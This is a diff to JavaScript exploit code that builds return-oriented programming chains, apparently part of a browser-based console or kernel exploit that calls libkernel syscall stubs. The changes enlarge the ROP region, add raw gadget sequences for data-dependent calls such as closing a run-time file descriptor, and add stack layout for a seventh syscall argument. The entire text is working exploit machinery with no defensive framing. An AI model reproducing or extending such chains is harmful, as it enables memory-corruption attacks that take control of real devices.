@@ -1,6 +1,6 @@
 //#region Constants
 const ROP_H = 0x4000;
-const ROP_LIMIT = ROP_H + 0x1800;
+const ROP_LIMIT = ROP_H + 0x7000;
 const PIVOT_BUF = 0x380;
 const PIVOT_BUF_ARG = 0x388;
 const CHAIN_SENTINEL_LO = 0xdeadbeef;
@@ -31,9 +31,34 @@ function build_call_sequence(stage, targets, calls, c1, results) {
 
   for (let index = 0; index < calls.length; index++) {
     const call = calls[index];
+    // Raw entries emit an explicit gadget/qword sequence and bypass the fixed
+    // argument pops and the result store. Used for data-dependent calls such
+    // as close(*(u32*)&buffer), where the fd only exists at run time.
+    if (call.raw) {
+      for (const word of call.raw) emit(to_bigint(word));
+      continue;
+    }
     emit_pair(targets.pop_rax, to_bigint(call.rax === undefined ? 0 : call.rax));
     for (let i = 0; i < regs.length; i++) emit_pair(regs[i], to_bigint(call.args && call.args[i] !== undefined ? call.args[i] : 0));
     emit(to_bigint(call.address));
+    const stackArgs = Array.isArray(call.stack_args) ? call.stack_args : [];
+    if (stackArgs.length) {
+      // SysV: on entry [rsp] is the return address and args 7+ start at
+      // [rsp+8]. The libkernel stubs are leaves, so the kernel reads arg7
+      // from [rsp+8] at `syscall`.
+      //   [rsp+0]  pop_rdi   <- stub returns here
+      //   [rsp+8]  arg7      <- popped into rdi (rax preserved)
+      //   [rsp+16] pop_rdi   <- bridge; pops a dummy, then returns to the
+      //                         store sequence (or the next call)
+      //   [rsp+24] dummy
+      // `resume` here must be a code gadget, never a stack address: `ret`
+      // treats it as the next RIP.
+      if (stackArgs.length !== 1) throw new Error('STACK_ARGS_UNSUPPORTED');
+      emit(targets.pop_rdi);
+      emit(to_bigint(stackArgs[0]));
+      emit(targets.pop_rdi);
+      emit(0);
+    }
     if (results) {
       emit_pair(targets.pop_rdi, stage.backing + results + index * 8);
       emit(targets.store_rax);
